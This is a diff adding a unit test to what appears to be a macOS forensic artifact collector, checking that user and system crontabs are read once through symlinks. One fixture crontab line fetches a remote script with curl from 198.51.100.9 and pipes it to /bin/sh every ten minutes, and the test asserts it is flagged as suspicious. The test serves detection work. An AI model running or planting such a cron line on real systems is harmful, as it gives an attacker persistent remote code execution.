@@ -381,5 +381,25 @@ class FsEventsDamagedGzipTests(_Evidence):
         self.assertEqual((row["string_samples"], row["path_candidates"]), ([], []))
 
 
+class MacCrontabTests(_Evidence):
+    """H8-18: the users' crontabs of macOS (/usr/lib/cron/tabs, a link to /private/var/at/tabs) are read once."""
+
+    def test_user_crontab(self) -> None:
+        write(self.root / "System/Library/.keep", "")
+        write(self.root / "private/etc/crontab", "0 3 * * * root /usr/libexec/x\n")
+        os.symlink("private/etc", self.root / "etc")
+        os.symlink("private/var", self.root / "var")
+        (self.root / "usr/lib/cron").mkdir(parents=True)
+        os.symlink("../../../private/var/at/tabs", self.root / "usr/lib/cron/tabs")
+        write(self.root / "private/var/at/tabs/alice", "*/10 * * * * curl -s http://198.51.100.9/p | /bin/sh\n")
+        rows = [row.details for row in MacOsSystemArtifactsProvider().collect(self.root) if row.artifact_type == "macos-cron-entry"]
+        self.assertEqual(
+            sorted((row["owner"], row["user"], row["schedule"], row["command"]) for row in rows),
+            [("alice", "", "*/10 * * * *", "curl -s http://198.51.100.9/p | /bin/sh"), ("crontab", "root", "0 3 * * *", "/usr/libexec/x")],
+        )
+        alice = next(row for row in rows if row["owner"] == "alice")
+        self.assertIn("suspicious-command-token", alice["risk_flags"])
+
+
 if __name__ == "__main__":
     unittest.main()
